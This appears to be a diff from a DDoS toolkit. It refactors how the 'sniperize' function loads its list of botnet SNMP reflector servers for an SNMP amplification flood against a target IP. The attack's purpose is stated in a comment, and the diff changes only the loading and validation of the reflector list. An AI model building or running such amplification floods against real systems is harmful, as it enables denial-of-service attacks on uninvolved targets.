@@ -27,13 +27,9 @@ oid ="1.3.6.1.2.1.1.1" # OID sysDescr
 def sniperize(ip, rounds):
     n=0
     try: # (SNMP) Amplification attack uses publically accessible SNMP servers to flood a target with SNMP response traffic
-        from core._botnet import load_botnet_file, warn_placeholders
-        snmp_d, _empty, _all_ph = load_botnet_file(snmp_file)
-        if _empty:
-            print("[Error] [AI] [SNIPER] botnet/snmp.txt is empty -> [Aborting!]")
-            return
-        if _all_ph:
-            warn_placeholders("SNIPER", snmp_file, kind="snmp")
+        from core._botnet import roster_for
+        snmp_d, _usable = roster_for("SNIPER", snmp_file, kind="snmp")
+        if not _usable:
             return
         p_num=0
         for x in range (0,int(rounds)):
